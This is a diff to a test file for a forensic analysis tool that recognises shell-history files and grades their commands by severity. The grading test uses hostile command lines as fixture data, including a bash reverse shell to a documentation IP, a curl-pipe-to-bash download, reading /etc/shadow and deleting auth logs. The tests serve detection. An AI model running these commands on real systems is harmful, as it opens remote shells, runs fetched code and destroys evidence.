@@ -1,8 +1,10 @@
 import { describe, it, expect } from "vitest";
 import {
+  isShellHistoryFile,
   looksLikeBashHistory,
   parseShellHistory,
   parseShellHistoryFile,
+  shellHistoryGrade,
   userFromHistoryFilename,
 } from "../../src/analysis/bashHistoryImport.js";
 import { correlateEvents } from "../../src/analysis/correlate.js";
@@ -297,5 +299,50 @@ describe("userFromHistoryFilename", () => {
     expect(userFromHistoryFilename("0001_nina.kapoor.bash_history")).toBe("nina.kapoor");
     expect(userFromHistoryFilename("root.zsh_history")).toBe("root");
     expect(userFromHistoryFilename("0007_svc-backup.bash_history")).toBe("svc-backup");
+  });
+});
+
+// #4229: Velociraptor reads the same files line by line, and its rows name the file by its path.
+describe("isShellHistoryFile", () => {
+  it.each([
+    "/root/.bash_history",
+    "/home/user1.example/.zsh_history",
+    "/home/user1.example/.ash_history",
+    "/Users/user1/.zsh_sessions/0A1B2C3D.history",
+    "C:\\Users\\jdoe23456789\\.bash_history",
+    ".bash_history",
+  ])("is true for %s", (path) => {
+    expect(isShellHistoryFile(path)).toBe(true);
+  });
+
+  it.each([
+    "/home/user1.example/.python_history",
+    "/home/user1.example/.mysql_history",
+    "/home/user1.example/.bashrc",
+    "/home/user1.example/.bash_history/notes.txt",
+    "C:\\Users\\jdoe23456789\\ConsoleHost_history.txt",
+    "",
+  ])("is false for %s", (path) => {
+    expect(isShellHistoryFile(path)).toBe(false);
+  });
+});
+
+describe("shellHistoryGrade", () => {
+  it.each([
+    "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1",
+    "curl http://203.0.113.5/a.sh | bash",
+    "cat /etc/shadow",
+    "history -c",
+    "rm -rf /var/log/auth.log",
+    "crontab -e",
+    "sudo -l",
+    "wget http://203.0.113.5/a.bin",
+    "whoami",
+    "ls -la",
+  ])("gives %s the grade of the imported file, with and without a zsh time", (line) => {
+    const [row] = parseShellHistoryFile(line).events;
+    const wanted = { severity: row.severity, mitre: row.mitreTechniques ?? [] };
+    expect(shellHistoryGrade(line)).toEqual(wanted);
+    expect(shellHistoryGrade(`: 1715688062:0;${line}`)).toEqual(wanted);
   });
 });
